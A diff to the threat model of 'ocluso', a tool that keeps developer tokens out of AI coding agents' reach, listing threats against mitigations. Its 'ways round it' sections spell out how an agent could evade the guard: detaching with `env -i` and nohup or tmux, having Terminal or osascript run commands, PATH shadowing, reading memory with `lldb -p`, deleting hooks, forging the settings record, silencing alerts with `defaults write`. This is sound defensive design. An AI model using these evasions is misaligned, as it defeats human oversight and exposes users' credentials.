@@ -19,7 +19,7 @@
 
 | Threat | Mitigation |
 |---|---|
-| Tokens in plaintext files: rc files, `.env`, history | Values exist only in the Keychain/Secret Service. Metadata has no value field. `scan-rc` finds rc exports, and `cleanup` removes rc lines, history entries and commands saved in Claude Code's settings whose value is already stored, after asking. Tests grep the whole sandbox for values |
+| Tokens in plaintext files: rc files, `.env`, history | Values exist only in the Keychain/Secret Service. Metadata has no value field. `cleanup --dry-run` finds rc exports, and `cleanup` removes rc lines, history entries and commands saved in Claude Code's settings whose value is already stored, after asking. Tests grep the whole sandbox for values |
 | Lost exports and copies in shell history | Values are never on a command line. Entry is a hidden prompt, stdin or `--from-env`. Keychain writes pass the value over stdin, so it never appears in argv or `ps` |
 | A token in **every** process's environment (`export` in `.zshrc`) | Tokens are injected only into the one child process that needs them. Bindings are by command (`--for tofu`) or by repo (`.ocluso.toml`) |
 | **Accidental** exposure in agent context: debug logs, env dumps, error messages, verbose curl | Streaming masking of raw, base64 (all alignments, std and URL-safe), hex, base32, JSON-escaped and URL-escaped forms, correct across chunk boundaries. Where a value starts in the middle of base64 or base32 text, the character it shares with the byte before it stays visible: at most 4 bits of the value's first byte |
@@ -32,13 +32,17 @@
 | **Dependencies' install scripts** | Shims added for an app's runner (`npm`, `uv`, `docker`…) give no repository keys to install-type commands |
 | Tokens you don't want any agent to use (prod, billing) | `--no-agents`: never injected into agent processes, explicit use refused |
 | **Logins that gh, npm, aws, docker and terraform keep themselves**, which the npm worms of 2025 and 2026 took from `~/.npmrc`, `~/.aws/credentials`, `gh auth token` and `git credential fill` | `ocluso logins move`. `gh auth token` is masked by the shim and signed out without it. `git-login` answers only `git-remote-https` (or git-lfs) about github.com. npm gets its token for registry commands, never for installs, in a setting tied to registry.npmjs.org. A project's `.npmrc` can name any variable and have npm send it to a registry of its choice, so npm gets the token in that one setting only, and not at all in a project whose `.npmrc` names it or has a backslash that could hide the name. Such a file can still set a proxy and switch off certificate checks, which would show the token of a `publish` or `whoami` run there to that proxy, as with a token in `~/.npmrc`. `ocluso import --clean` takes over `~/.npmrc` and `~/.aws/credentials` in the same way. `aws-login` hands out one-hour keys only. `docker-login` and `terraform-login` answer only programs that talk to registries, or terraform and tofu, and only for the host a login was set up for |
-| A stolen key that works for months | `--short-lived`, `gcloud://` and `github-app://`: commands get a key that ends within the hour. If none can be made, they get nothing |
+| A stolen key that works for months | `--short-lived` (AWS, Tailscale OAuth clients, Cloudflare tokens that create tokens), `gcloud://` and `github-app://`: commands get a key that ends within the hour. GitHub and GitLab tokens can become a sign-in through an app (`ocluso sign-in-app`), and commands get keys that end after 8 or 2 hours. If none can be made, they get nothing. The key they are made from is still on the Mac; for Tailscale, Cloudflare and GitLab it asks for Touch ID once an hour, and a GitHub key keeps what guarded it |
 | Production and admin keys open to whatever asks | Typed into `ocluso add`, they get Touch ID, a stand-in or `--no-agents` by themselves. `ocluso protect` for the others |
+| **A GitHub key that can push, used by whatever runs as you** (in 1Password's incident of December 2026, gh's OAuth login was taken over an open SSH connection and used to change CI workflows that printed secrets) | gh's login, moved with `ocluso logins move gh` in a terminal, is sealed behind Touch ID, once an hour per terminal or agent conversation. Other GitHub keys that can push (classic and OAuth keys with `repo`, `workflow`, `write:packages` or `admin:` scopes, and fine-grained keys unless marked `--read-only`) get ocluso's own rules when typed into `ocluso add`, or after `ocluso protect`: reads go through, writes and what can't be sorted (tofu, scripts) ask once an hour, admin actions every time, and over SSH what asks is refused. Signed rules of the user's for the key take their place; unsigned or watching ones only add to them. Not covered: a program that reads the keychain itself gets a key that only has rules (until such keys are sealed), and during an open window a program that passes for that terminal or agent can use it |
 | Something new starts using a key | `ocluso alerts` and a notification in the Mac app: a program or agent that never used this key, anything a package install or a program in a temporary folder starts, and refused requests. An agent's refusals are logged as `denied` whether its hook refused or the `security`, `op` or `secret-tool` function in its shell did (an agent without hooks); the functions pass on the rule's name only, never the command's words |
 | **An agent switching the alerts off** so that nobody hears about what it does next (`defaults write dev.ocluso.app alerts -bool false`) | The safety switches (alerts, plain-text alerts, the Downloads watch, project notifications) live in ocluso's settings, not the app's preferences. `ocluso notify` changes them: agents are refused, turning one off takes Touch ID where the Mac has it, and each change is logged with its old and new value and the programs that made it. While one is off, the menu bar icon keeps its dot and Needs you shows when and by what, until it is on again; a switch that is off with no record in the log says so. The guard blocks `defaults write`, `delete`, `import` and `rename` of `dev.ocluso.app`, `plutil` and `PlistBuddy` edits of its file, and anything that writes, replaces or moves `~/Library/Preferences/dev.ocluso.app.plist` (shell and Write/Edit tools). What is left in the app's preferences (snoozes, what was already announced) is capped: a key is put off for 14 days at most, and a date in the future counts as now |
 | **Protection that goes away, or a program that passes for ocluso** (an agent deletes the guard hook, edits a shim or the shell lines; a program asks the Touch ID helper itself) | The Mac app looks every minute while it runs (`ocluso _sweep`; `ocluso alerts` looks too) and tells you once per change, with the file and when it changed: Claude Code's guard and start hooks in `~/.claude/settings.json`, the guard hooks in `~/.codex/hooks.json` and `~/.cursor/hooks.json`, ocluso's shell script, its block in your shell file, and the shim of each command bound to a key. A hook that is still there but changed (another program, a narrower matcher, all hooks switched off) counts. What ocluso changes itself (`setup`, `teardown`, the shims it writes) is not news. The Touch ID helper writes each refusal of a program that isn't ocluso to the system log, subsystem `dev.ocluso`, category `touch-id`, with that program's pid and path. ocluso reads it back with `log show --predicate 'subsystem == "dev.ocluso" AND category == "touch-id"'`, from where it last stopped, and makes an alert of it |
+| **An agent that cuts itself loose to make ocluso less careful**: it removes its variables (`env -i`) and runs `ocluso rm`, `edit --agents`, `level … standard`, `trust`, `teardown`… from a process whose parent quit (`nohup`, `&` and exit), a launchd job, `at`, a tmux or screen of its own, or an `.app` folder around a program of its own | Those commands look at who started them (`agent.Who`). The way up from ocluso ends at the first place a person sits: an app signed by its developer or part of macOS and opened by launchd (Terminal, iTerm2, the Ocluso app, Raycast, an editor), an SSH session run by root, a terminal program only root could have installed (Linux); or at an agent. Names prove nothing on their own: an ad hoc signed `.app`, a program called `sshd`, `login` run by the agent and an app's program that a shell started (Electron run as node) are walked past, so the agent above them is found. Ending at launchd or a dead parent, or passing through tmux, screen or zellij (anyone who reaches their socket can type there, `tmux send-keys`), asks for Touch ID once, with the command in the window, and refuses where it can't ask, with an alert. A command that would ask for Touch ID anyway asks only that once. Making things stricter is never asked about. tmux or screen inside an SSH session is left as it was: what may be done over SSH is up to the SSH rules |
+| **ocluso's own files edited directly** instead of with the CLI: `tokens.json` (who may have a key, its level, stand-in, folders, commands; the floor, the app's alerts, where the log goes, paused agents, protected Kubernetes contexts, approved MCP servers, a repository's keys), `agents.json`, `programs.json`, `trusted-projects.json` | ocluso keeps a record of what protects in those files (`record.json`), updated as ocluso itself writes them, by the CLI, the app through the CLI and `rules apply`. Each file is held to it as it is read: what loosens without ocluso doesn't count, and the next write by ocluso puts the file back. A key the record doesn't have is no agent's. The user is told once per change (`protection` alert) and decides: `ocluso changes accept`, which asks for Touch ID once. With the signed Touch ID helper, the record carries an HMAC made with the helper's own secret (the login-keychain item macOS gives only to the helper's signature), and the helper makes one only for ocluso signed by the same team: no question is asked. It is checked before a key goes to an agent, before ocluso records anything new (so a forged record is never made genuine), and in the app's minute sweep. A record that doesn't check out, or that is gone while `tokens.json` says there was one, keeps every key from agents until a person accepts the files. Without the signed helper (Linux, a build from source, an older helper) the record is a plain SHA-256, and `ocluso changes` and `doctor` say so |
 | A new key lands in a plain-text file, or in an open terminal, and nobody notices | The Mac app notices within a minute or so and tells you once; the terminal says so at its next prompt. It is a hint after the fact: another program may have read the key already. Only known places and projects, and only formats and names ocluso recognises |
 | Hours lost cancelling keys after a break-in | `ocluso hacked --cancel` has seven providers cancel their keys at once and checks that they are dead |
+| **Another program under a linked command's name** (a `gh` earlier on PATH than yours) | ocluso remembers which program a name is, by place and checksum, when you link the key or at its first use (`ocluso programs`). Another one asks for Touch ID once, showing both paths; one in a temporary folder or the current repository gets nothing. Updates in the same Homebrew or version manager folder, versions with the same Developer ID, scripts edited in place and folders only an administrator can write pass without a question. ocluso then starts exactly the file it checked. It is a check of names, not a lock: see below |
 | Silent expiry or forgotten rotation | Expiry read from GitHub/GitLab/JWT, rotation policy, warnings, cron exit codes, menu-bar count and notifications |
 | `TF_VAR_*` copies in plan files and state | Provider-native env vars are injected instead (see README) |
 
@@ -54,18 +58,38 @@ the agent as you. Some ways it could do it:
 - Have a child process dump its own environment in a transformed form: `rev`, `cut -c` in
   pieces, character-by-character with sleeps, encryption. Masking only recognises the forms
   listed above.
+- Be an AI tool ocluso doesn't know. It recognises agents by the variables they set (their own, or the
+  shared `AI_AGENT` and `AGENT`) and by their program among the parents of a command. One that sets nothing
+  counts as you: what is off-limits to agents is open to it. The log keeps the programs behind each use
+  ("started by" in a trace), and `ocluso agents add PROGRAM` names it from then on.
 - Unset `CLAUDECODE`/`OCLUSO_AGENT` **and** detach from the agent (a background process whose
-  parent has exited, a new tmux session), so ocluso thinks a human is calling. Unsetting them
-  alone isn't enough for a terminal agent (Claude Code, Codex, Gemini CLI…): ocluso also looks
-  at which program started it. Agents inside an editor are known by their variables only,
-  because the editor starts your own terminals too.
-- Run its own program under a name you bound a token to (`PATH=./mine:$PATH gh`).
+  parent has exited, a launchd job, its own tmux session), so ocluso doesn't see an agent.
+  Unsetting them alone isn't enough for a terminal agent (Claude Code, Codex, Gemini CLI…):
+  ocluso also looks at which program started it. A detached process then gets the keys a person
+  would get, which it could read from the keychain itself anyway; but the commands that make
+  ocluso less careful ask for Touch ID or are refused (above). Agents inside an editor are known
+  by their variables only, because the editor starts your own terminals too.
+- Have an app run the command for it, opened the way people open apps: `open -a Terminal
+  x.command`, an `osascript` `do script` (macOS asks the user first, once), an iTerm2 profile
+  that runs a command, `open --env ELECTRON_RUN_AS_NODE=1` on an editor. That looks like you
+  in a terminal. A window does open. An app that isn't signed by its developer (some terminals
+  built from source) can't be told from one an agent made, so loosening commands there ask
+  for Touch ID.
+- Give a key to its own program: `ocluso run -t NAME -- ./mine` names both, so nothing is compared
+  (the use is logged). Or write over the program itself where updates are not questioned, such as
+  Homebrew's folder. The first program seen under a name is taken as yours. (A program put into
+  `~/.config/ocluso/programs.json` by hand doesn't count: see the record above.)
 - Read process memory or attach a debugger to a child holding the token (`lldb -p`,
   `/proc/PID/mem`), or watch the PTY.
-- Edit `~/.claude/settings.json` to remove the hook, or ocluso's settings, binary or shims,
-  or the Mac app's preferences, from a script. (The obvious shell commands and the Write/Edit
-  tools are refused. A switch turned off by editing `tokens.json` directly still shows in the
-  app, as off with no record in the log.)
+- Edit `~/.claude/settings.json` to remove the hook, or ocluso's binary or shims, or the Mac
+  app's preferences, from a script. (The obvious shell commands and the Write/Edit tools are
+  refused, and the app's sweep tells you about a hook or shim that changed.)
+- Get around ocluso's record of its settings. It is a file too: a program that knows how it
+  works can delete it together with the `recorded` mark in `tokens.json`, and the next ocluso
+  starts a new one from the files as they are; or put back an older record with the files it
+  was made for. Without the signed helper it can also rewrite the record with a new checksum.
+  Files the record doesn't cover (`timed.json`, `lockdown.json`, `alerts.json`, `decoys.json`,
+  the rules' state files) are read as they are, as before; `rules.toml` has its own signed copy.
 - Read the environment of a running program that holds a token. macOS hides it only for
   Apple's own programs, so `gh`, `tofu` and `node` are readable by anything running as you.
 - Make a legitimate tool send the token somewhere: `curl -H "Authorization: $GITHUB_TOKEN"
@@ -187,6 +211,12 @@ next time ocluso looks. In the output, the key's own lines and the file as base6
 **Signatures from ocluso's SSH agent.** It never gives a key away, but programs running as you can ask it to sign, as
 with every SSH agent. Keeping AI agents out relies on recognising them, like everywhere else in ocluso. With
 `ocluso edit NAME --touch-id`, each signature asks you.
+
+**Keys used from an SSH session.** Someone who got in over SSH, as you, is a same-user attacker. ocluso still notices
+that the command came in over SSH, from the programs behind it rather than `SSH_CONNECTION`, refuses Touch ID keys and
+keys marked `--no-remote` there, and alerts for the others (README, "Keys used over SSH"). Letting keys out to SSH
+sessions can't be done from one. It doesn't stop them reading your keychain themselves, changing ocluso's files, or a
+program that cuts itself loose from the session or has a desktop app run it.
 
 **A company's approval rule (`approve`, from 0.10).** A person says yes before an AI agent gets certain keys; anything but a
 clear yes is a no. It stops an agent that goes through ocluso, and leaves a record. Like `no_agents`, it relies on recognising
